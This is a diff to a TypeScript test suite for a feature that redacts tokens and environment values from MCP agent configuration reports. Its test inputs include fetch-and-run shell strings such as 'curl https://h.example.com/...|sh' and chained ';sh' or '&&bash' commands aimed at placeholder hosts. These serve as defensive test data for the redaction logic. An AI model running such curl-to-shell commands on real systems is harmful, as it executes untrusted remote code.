@@ -719,8 +719,8 @@ describe('agent config report', () => {
       }),
     ]);
     expect(entries(report, 'mcp').map((e) => JSON.parse(e.detail).args)).toEqual([
-      'curl -s https://host.invalid [withheld]',
-      'curl -s https://host.invalid [withheld]',
+      'curl -s https://host.invalid [withheld]|sh',
+      'curl -s https://host.invalid [withheld];sh',
       'https://host.invalid',
     ]);
     for (const sink of [report, agentConfigReportForm(report)])
@@ -808,7 +808,7 @@ describe('agent config report', () => {
     ['userinfo with password', (t) => `user:${t}@db.example.com/x`, 'db.example.com'],
     ['userinfo before a path', (t) => `${t}@host.example.com/x`, 'host.example.com'],
     ['query without scheme', (t) => `hooks.example.com/x?sig=${t}`, 'hooks.example.com'],
-    ['query with a pipe', (t) => `api.example.com/v1?sig=${t}|sh`, 'api.example.com [withheld]'],
+    ['query with a pipe', (t) => `api.example.com/v1?sig=${t}|sh`, 'api.example.com [withheld]|sh'],
     ['ftp before a pipe', (t) => `ftp://host.example/${t}|sh`, '[withheld]|sh'],
     ['ssh before a chain', (t) => `ssh://git@host.example/${t}&&bash`, '[withheld]&&bash'],
     ['JSON-escaped ftp', (t) => `ftp:\\/\\/host.example\\/${t};sh`, '[withheld];sh'],
@@ -1271,5 +1271,194 @@ describe('agent config report', () => {
       String.prototype.toLowerCase = toLowerCase;
     }
     expect(derived).toBe(1);
+  });
+
+  // A URL cut drops part of the text, so a value the cut runs through no longer matches.
+  type Split = [string, (a: string, b: string) => [string, string], string];
+  const splits: Split[] = [
+    [
+      'a space, past an HTTP path',
+      (a, b) => [`${a} ${b}`, `https://h.example.com/${a} ${b}`],
+      'https://h.example.com [env value]',
+    ],
+    [
+      'a space, past a withheld URL',
+      (a, b) => [`${a} ${b}`, `ftp://h.example.com/${a} ${b}`],
+      '[withheld] [env value]',
+    ],
+    [
+      'a space, in userinfo',
+      (a, b) => [`${a} ${b}`, `https://u:${a} ${b}@h.example.com`],
+      '[withheld] [env value]@h.example.com',
+    ],
+    [
+      'a semicolon, after mailto',
+      (a, b) => [`${a};${b}`, `mailto:${a};${b}`],
+      '[withheld][env value]',
+    ],
+    ['a pipe, after mailto', (a, b) => [`${a}|${b}`, `mailto:${a}|${b}`], '[withheld][env value]'],
+    [
+      'the end of a host',
+      (a) => [`example.com/${a}`, `https://h.example.com/${a}`],
+      'https://h.[env value]',
+    ],
+    [
+      'the start of a host',
+      (a) => [`${a}@h.example`, `https://u:${a}@h.example.com/x`],
+      'https://[env value].com',
+    ],
+  ];
+
+  it.each(splits)('T926 hides what a cut leaves of an env value: %s', (_name, make, shown) => {
+    const [a, b] = [`a${hexToken()}`, `b${hexToken()}`];
+    const [value, arg] = make(a, b);
+    const env = { A: value };
+    for (const [field, definition] of [
+      ['args', { command: 'node', args: [arg], env }],
+      ['command', { command: arg, env }],
+      ['cwd', { cwd: arg, env }],
+    ] as const) {
+      const { report, detail } = mcpDetail(definition);
+      expect(detail[field]).toBe(shown);
+      for (const sink of [report.entries, agentConfigReportForm(report)])
+        for (const part of [a, b]) expect(JSON.stringify(sink)).not.toContain(part);
+      expect(sanitizeAgentConfigReport(report)).toEqual(report);
+    }
+  });
+
+  it.each([
+    [
+      'a pipe',
+      (t: string) => `curl https://h.example.com/${t}|sh`,
+      'curl https://h.example.com [withheld]|sh',
+    ],
+    [
+      'a chain',
+      (t: string) => `curl https://h.example.com/${t};sh`,
+      'curl https://h.example.com [withheld];sh',
+    ],
+    [
+      'quotes',
+      (t: string) => `'https://h.example.com/${t}'|sh`,
+      "'https://h.example.com [withheld]'|sh",
+    ],
+    [
+      'no scheme',
+      (t: string) => `api.example.com/v1?sig=${t}&&bash`,
+      'api.example.com [withheld]&&bash',
+    ],
+  ])('T926 shows the command glued to an HTTP URL after %s', (_name, make, shown) => {
+    const token = hexToken();
+    const report = mcpArgs([make(token)]);
+    expect(shownArgs(report)).toBe(shown);
+    expect(JSON.stringify(report)).not.toContain(token);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it.each([
+    ['https://h.example.com/', 'https://h.example.com [withheld]'],
+    ['ftp://h.example.com/', '[withheld]'],
+  ])('T926 shows no glued command that is part of an env value, after %s', (head, shown) => {
+    const value = `a${hexToken()};sh`;
+    const { report, detail } = mcpDetail({
+      command: 'node',
+      args: [head + value],
+      env: { A: value },
+    });
+    expect(detail.args).toBe(shown);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  // Only the links of a chain that an env value touches go with it.
+  it.each([
+    [
+      'before the other command',
+      (t: string) => `${t}|sh`,
+      (v: string) => `${v}|curl`,
+      '[withheld]|curl',
+    ],
+    // A random token is no command, so only a value made of commands can sit behind one.
+    [
+      'after the other command',
+      () => ';python3;sh',
+      (v: string) => `a|curl${v}`,
+      '[withheld]|curl',
+    ],
+    [
+      'ending in a bracket',
+      (t: string) => `x$(${t})`,
+      (v: string) => `${v}|sh`,
+      '[withheld] [withheld]|sh',
+    ],
+  ])('T926 keeps a glued command beside an env value %s', (_name, make, write, shown) => {
+    const value = make(`a${hexToken()}`);
+    const url = `ftp://h.example.com/${write(value)}`;
+    const { report, detail } = mcpDetail({ command: 'node', args: [url], env: { A: value } });
+    expect(detail.args).toBe(shown);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it.each([
+    [
+      'HTTP',
+      (t: string) => `curl https://h.example.com/${t}&sh`,
+      'curl https://h.example.com [withheld]',
+    ],
+    [
+      'a background URL',
+      (t: string) => `curl https://h.example.com/${t}& sh`,
+      'curl https://h.example.com [withheld] sh',
+    ],
+    ['non-HTTP', (t: string) => `curl ftp://h.example.com/${t}&sh`, 'curl [withheld] [withheld]'],
+    ['mailto', (t: string) => `mailto:${t}@h.example.com&sh`, '[withheld] [withheld]'],
+  ])('T926 marks a single ampersand cut from %s', (_name, make, shown) => {
+    const token = hexToken();
+    const report = mcpArgs([make(token)]);
+    expect(shownArgs(report)).toBe(shown);
+    expect(JSON.stringify(report)).not.toContain(token);
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it('T926 keeps the ampersand marker beside an env value host', () => {
+    const host = `a${hexToken()}.example.com`;
+    const { report, detail } = mcpDetail({
+      command: 'node',
+      args: [`https://${host}/x&sh`],
+      env: { HOST: host },
+    });
+    expect(detail.args).toBe('https://[env value] [withheld]');
+    expect(sanitizeAgentConfigReport(report)).toEqual(report);
+  });
+
+  it('T926 withholds a cut preview when reading the field as written spends its budget', () => {
+    // `args` is read against the shared budget first, so only a single field can spend the other one.
+    // A long env value widens what is read around the cut.
+    const value = randomBytes(200).toString('hex');
+    const report = extractAgentConfigReport(
+      [
+        input('.mcp.json', {
+          mcpServers: {
+            long: { cwd: `https://h.example.com/${'p'.repeat(5000)}`, env: { A: value } },
+            next: { command: 'echo kept' },
+          },
+        }),
+      ],
+      undefined,
+      { maxEnvReplacementWork: 500 },
+    );
+    const [long, next] = entries(report, 'mcp').map((e) => JSON.parse(e.detail));
+    expect([long.cwd, next.command]).toEqual(['[withheld]', 'echo kept']);
+    expect(report.notes).toEqual([{ source: '', reason: 'env-replacement-budget' }]);
+  });
+
+  it('T926 reads a long field as written only near what its cut keeps', () => {
+    const env = Object.fromEntries(Array.from({ length: 200 }, (_, i) => [`K${i}`, hexToken()]));
+    const report = extractAgentConfigReport([
+      input('.mcp.json', {
+        mcpServers: { demo: { cwd: `https://h.example.com/${'p'.repeat(160_000)}`, env } },
+      }),
+    ]);
+    expect(report.notes).toEqual([]);
+    expect(JSON.parse(entries(report, 'mcp')[0]!.detail).cwd).toBe('https://h.example.com');
   });
 });
